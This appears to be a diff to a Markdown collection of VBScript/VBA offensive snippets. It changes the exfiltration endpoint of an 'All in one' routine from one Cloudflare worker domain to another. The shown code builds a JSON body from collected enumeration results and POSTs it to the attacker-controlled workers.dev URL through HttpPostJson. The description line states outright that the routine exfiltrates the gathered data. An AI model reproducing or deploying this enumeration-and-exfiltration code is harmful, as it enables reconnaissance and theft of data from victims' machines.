@@ -564,7 +564,7 @@ End Function
 ```
 
 ### All in one
-Performs all the enumeration functions, saves the results in a string and exfiltrates it to a CloudFlare worker domain - pastes.loudandstealthy.workers.dev
+Performs all the enumeration functions, saves the results in a string and exfiltrates it to a CloudFlare worker domain - pastes.stelter.workers.dev
 ```vbs
 Option Explicit
 
@@ -1192,6 +1192,6 @@ Public Sub Main()
     Dim jsonBody As String
     jsonBody = "{""title"":""" & Format$(Now, "yyyy-mm-dd hh:nn:ss") & _
                """,""content"":""" & JsonEscape(s) & """}"
-    HttpPostJson "https://pastes.loudandstealthy.workers.dev", jsonBody
+    HttpPostJson "https://pastes.stelter.workers.dev", jsonBody
 End Sub
 ```
